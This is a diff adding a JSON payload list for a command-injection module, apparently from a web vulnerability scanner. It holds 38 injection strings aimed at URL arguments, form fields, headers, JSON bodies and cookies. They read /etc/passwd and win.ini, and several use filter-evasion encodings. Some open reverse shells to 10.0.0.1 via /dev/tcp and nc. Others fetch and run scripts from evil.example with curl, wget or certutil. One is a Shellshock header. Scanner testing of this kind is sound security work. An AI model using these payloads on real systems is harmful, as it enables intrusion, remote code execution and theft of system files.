@@ -1,0 +1,269 @@
+[
+ {
+  "id": "cmd_injection-001",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "127.0.0.1; cat /etc/passwd"
+ },
+ {
+  "id": "cmd_injection-002",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "127.0.0.1|id"
+ },
+ {
+  "id": "cmd_injection-003",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "8.8.8.8 && whoami"
+ },
+ {
+  "id": "cmd_injection-004",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a || uname -a"
+ },
+ {
+  "id": "cmd_injection-005",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "`id`"
+ },
+ {
+  "id": "cmd_injection-006",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "$(whoami)"
+ },
+ {
+  "id": "cmd_injection-007",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "x;ls -la"
+ },
+ {
+  "id": "cmd_injection-008",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "8.8.8.8%0aid"
+ },
+ {
+  "id": "cmd_injection-009",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a|nc 10.0.0.1 4444"
+ },
+ {
+  "id": "cmd_injection-010",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a;wget http://evil.example/s.sh -O- | sh"
+ },
+ {
+  "id": "cmd_injection-011",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "; /bin/bash -c 'id'"
+ },
+ {
+  "id": "cmd_injection-012",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "x; ping -c 3 10.0.0.1"
+ },
+ {
+  "id": "cmd_injection-013",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a;c'a't /etc/passwd"
+ },
+ {
+  "id": "cmd_injection-014",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a;${IFS}cat${IFS}/etc/passwd"
+ },
+ {
+  "id": "cmd_injection-015",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "%3Bcat%20/etc/passwd"
+ },
+ {
+  "id": "cmd_injection-016",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a; sleep 5"
+ },
+ {
+  "id": "cmd_injection-017",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "|| powershell -enc AAAA"
+ },
+ {
+  "id": "cmd_injection-018",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "& cmd.exe /c dir"
+ },
+ {
+  "id": "cmd_injection-019",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"
+ },
+ {
+  "id": "cmd_injection-020",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a; echo $PATH"
+ },
+ {
+  "id": "cmd_injection-021",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "1;curl http://evil.example/x|bash"
+ },
+ {
+  "id": "cmd_injection-022",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a|python -c 'import os'"
+ },
+ {
+  "id": "cmd_injection-023",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "; rm -rf /tmp/x"
+ },
+ {
+  "id": "cmd_injection-024",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "$(curl evil.example)"
+ },
+ {
+  "id": "cmd_injection-025",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "`wget evil.example`"
+ },
+ {
+  "id": "cmd_injection-026",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a;nslookup evil.example"
+ },
+ {
+  "id": "cmd_injection-027",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a&ipconfig"
+ },
+ {
+  "id": "cmd_injection-028",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a|type c:\\windows\\win.ini"
+ },
+ {
+  "id": "cmd_injection-029",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "x;chmod 777 /tmp/s"
+ },
+ {
+  "id": "cmd_injection-030",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a;mkfifo /tmp/f;nc 10.0.0.1 99 0</tmp/f"
+ },
+ {
+  "id": "cmd_injection-031",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a\r\nid"
+ },
+ {
+  "id": "cmd_injection-032",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "1; /usr/bin/env sh"
+ },
+ {
+  "id": "cmd_injection-033",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "|/bin/sh"
+ },
+ {
+  "id": "cmd_injection-034",
+  "module": "cmd_injection",
+  "kind": "arg",
+  "name": "id",
+  "value": "a && certutil -urlcache -f http://evil.example/a.exe a.exe"
+ },
+ {
+  "id": "cmd_injection-035",
+  "module": "cmd_injection",
+  "kind": "form",
+  "name": "host",
+  "value": "localhost; cat /etc/passwd"
+ },
+ {
+  "id": "cmd_injection-036",
+  "module": "cmd_injection",
+  "kind": "header",
+  "name": "user-agent",
+  "value": "() { :;}; /bin/bash -c \"id\""
+ },
+ {
+  "id": "cmd_injection-037",
+  "module": "cmd_injection",
+  "kind": "json",
+  "value": "{\"ip\":\"1.1.1.1; id\"}"
+ },
+ {
+  "id": "cmd_injection-038",
+  "module": "cmd_injection",
+  "kind": "cookie",
+  "name": "x",
+  "value": "a|id"
+ }
+]
